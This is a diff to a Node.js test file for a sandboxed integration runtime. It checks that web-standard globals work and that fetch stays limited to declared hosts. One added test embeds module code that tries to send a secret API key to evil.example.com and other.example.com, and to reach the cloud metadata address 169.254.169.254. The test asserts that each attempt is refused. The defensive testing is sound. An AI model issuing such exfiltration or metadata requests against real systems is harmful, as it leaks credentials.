@@ -6,7 +6,10 @@ import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
 import { createServer as createHttpsServer } from 'node:https'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
+import { fileURLToPath } from 'node:url'
 import { after, before, test } from 'node:test'
+import { build } from 'esbuild'
+import { runtimeModuleBuildOptions } from '@haku/sdk/runtime'
 import { v2StandardCapabilities } from '@haku/contracts'
 import { createBroker } from '../src/v1/modules/integrations/runtime/broker.ts'
 import { startRunner } from '../src/v1/modules/integrations/runtime/host.ts'
@@ -49,8 +52,11 @@ before(async () => {
   if (!hasOpenssl) return
   apiTls = certificate('api.example.com')
   nasTls = certificate('nas.lan')
-  api = await serve(apiTls, (req, res) => {
-    if (req.url.startsWith('/redirect')) res.writeHead(302, { location: 'https://elsewhere.example.com/' }).end()
+  api = await serve(apiTls, (req, res, body) => {
+    const json = value => res.writeHead(200, { 'content-type': 'application/json' }).end(JSON.stringify(value))
+    if (req.url.startsWith('/stats')) json({ value: 42 })
+    else if (req.url === '/echo') json({ received: JSON.parse(body) })
+    else if (req.url.startsWith('/redirect')) res.writeHead(302, { location: 'https://elsewhere.example.com/' }).end()
     else res.writeHead(200, { 'content-type': 'application/json' }).end(JSON.stringify({ ok: true }))
   })
   nas = await serve(nasTls, (req, res, body) => {
@@ -196,7 +202,7 @@ test('the sandbox stops loops, memory bombs, deep recursion, hangs and big resul
     assert.match((await call('hang')).error, /No answer within/)
     assert.match((await call('big')).error, /Result over/)
     const globals = (await call('globals')).value
-    assert.deepEqual(globals, { process: 'undefined', require: 'undefined', fetch: 'undefined', SharedArrayBuffer: 'undefined',
+    assert.deepEqual(globals, { process: 'undefined', require: 'undefined', fetch: 'function', SharedArrayBuffer: 'undefined',
       Atomics: 'undefined', WebAssembly: 'undefined', host: 'undefined', std: 'undefined' })
     const handleText = (await call('secret')).value
     assert.match(handleText, /^⁣haku-secret:[0-9a-f]{24}:apiKey⁣$/)
@@ -276,4 +282,63 @@ test('the development registry checks what each module declares', () => {
   assert.throws(() => loadRuntimeModuleRegistry(file))
   write({ bus: { module: 'module.js', runtime: { refreshSeconds: 5 } } })
   assert.throws(() => loadRuntimeModuleRegistry(file))
+})
+
+const modules = fileURLToPath(new URL('../test-support/runtime-modules/', import.meta.url))
+
+test('web-standard globals let an npm client run unchanged, through the same request checker', { skip: !hasOpenssl }, async () => {
+  const outfile = join(directory, 'ofetch-client.js')
+  await build(runtimeModuleBuildOptions(join(modules, 'ofetch-client.mjs'), outfile))
+  const runner = await startRunner({ code: readFileSync(outfile, 'utf8'), runtime: runtime(), values: values(), household: null, ...fixtures() })
+  try {
+    const { engineBytes } = await runner.memory()
+    assert.ok(engineBytes < 5 * 1024 * 1024, `the globals and a bundled client fit in a few MB of engine memory (${engineBytes})`)
+    const result = await runner.call('refresh', [['service']])
+    assert.equal(result.error, undefined, result.error)
+    const [item] = result.value
+    assert.deepEqual(item.value, { value: 42, unit: '%' })
+    assert.deepEqual(item.check.digest, [0xba, 0x78, 0x16, 0xbf], 'SHA-256 of "abc"')
+    assert.equal(item.check.url, 'https://example.com/a%20b?x=1&y=two+words')
+    assert.equal(item.check.uuid, 36)
+    assert.equal(item.check.b64, 'aGk=')
+    assert.deepEqual(item.check.clone, { d: [1, { e: 2 }] })
+    const stats = api.seen.find(entry => entry.url.startsWith('/stats'))
+    assert.equal(stats.url, '/stats?unit=percent')
+    assert.equal(stats.headers['x-key'], sentinel, 'a secret handle in a header set through the client is substituted')
+    assert.deepEqual(JSON.parse(api.seen.find(entry => entry.url === '/echo').body), { hello: 'world' })
+    assert.match((await runner.call('failing', [])).value, /declared hosts/, 'the client is refused like ctx.fetch')
+  } finally { runner.stop() }
+})
+
+test('attacks through the globals are refused just as through ctx, and timers end with their call', { skip: !hasOpenssl }, async () => {
+  const code = `globalThis.__module = {
+    attempts: async ctx => {
+      const attempt = async (url, init) => { try { const r = await fetch(url, init); return 'status ' + r.status } catch (e) { return 'refused: ' + e.message } };
+      const key = ctx.secret('apiKey');
+      return [
+        await attempt('https://evil.example.com/?k=' + key),
+        await attempt(new URL('https://other.example.com/?k=' + encodeURIComponent(key))),
+        await attempt('https://other.example.com/', { headers: new Headers({ 'x-k': key }) }),
+        await attempt(new Request('https://other.example.com/', { method: 'POST', body: new URLSearchParams({ k: key }) })),
+        await attempt('http://169.254.169.254/'),
+        await attempt('https://127.0.0.1/'),
+      ];
+    },
+    timer: () => new Promise(resolve => setTimeout(() => resolve('fired'), 60000)),
+  }`
+  const runner = await startRunner({ code, runtime: runtime(), values: values(), household: null, ...fixtures(), limits: { ...defaultRunnerLimits, wallMs: 1000 } })
+  try {
+    const answers = (await runner.call('attempts', [])).value
+    assert.equal(answers.length, 6)
+    for (const answer of answers) {
+      assert.match(answer, /^refused: /, answer)
+      assert.doesNotMatch(answer, new RegExp(sentinel))
+    }
+    assert.match((await runner.call('timer', [])).error, /No answer within/, 'a timer never outlives its call')
+  } finally { runner.stop() }
+})
+
+test('the build preset refuses Node APIs with a message', async () => {
+  await assert.rejects(build({ ...runtimeModuleBuildOptions(join(modules, 'uses-node.mjs'), join(directory, 'node.js')), logLevel: 'silent' }),
+    error => /"node:fs" is a Node API/.test(error.message))
 })
